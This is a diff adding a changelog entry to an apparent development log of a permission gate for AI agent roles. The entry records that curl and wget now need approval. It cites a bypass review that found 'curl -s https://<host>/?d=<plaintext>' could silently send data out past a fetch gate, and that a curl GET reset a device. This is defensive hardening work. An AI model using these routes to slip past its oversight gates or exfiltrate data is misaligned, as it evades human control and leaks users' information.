@@ -706,3 +706,11 @@ Proof: the eleven forms are fail rows in tests/test_probe_report.py (37 pass); t
 Open: the same widening applies to every probe header (stricter only).
 Next: fix G, the investigator's curl.
 verified: tree 145115004f62f969aff727b9627465b4f1594ede · tests/test_probe_report.py, test_cobot_rules -k report, ruff
+
+## 2026-11-28 — cobot-reverse bypass fix G: the investigator's curl and wget ask
+Changed: _cobot_reverse.probe_fetch asks for curl and wget as cobot:investigator in every form (a glob in the URL, sh -c, a path), called per segment from judge_bash; the consultant's and the auditor's curl -s rows are unchanged; the investigator's corpus test admits the fetchers beside the inspect tools; a comment in default.rules points at the check. A row was tried first and dropped: a ? in the URL makes the segment holed, and the holed path never met the prompt-only row.
+Why: bypass review 2026-11-28, BLOCKER: curl -s https://<host>/?d=<plaintext> was silent for the probe through the consultant's read list, past story 6's WebFetch gate; MAJOR: curl -s GET to a device acted (Tasmota cmnd=Reset). Decision 35 amended again: a probe's fetch asks; the debug lead already fetches (debug step 2).
+Proof: six ask rows (and the consultant unchanged) in tests/test_reverse_gate.py; test_reverse_gate, test_investigator and test_secret_reads_gate pass; ruff clean.
+Open: gh api repos/* GETs stay silent for every read-only agent (their path can carry text; GitHub only).
+Next: fix H, other device reaches, then the docs.
+verified: tree 434112e61576d513343dd9eba0f05a0989607235 · tests/test_reverse_gate.py, tests/test_investigator.py, tests/test_secret_reads_gate.py, ruff
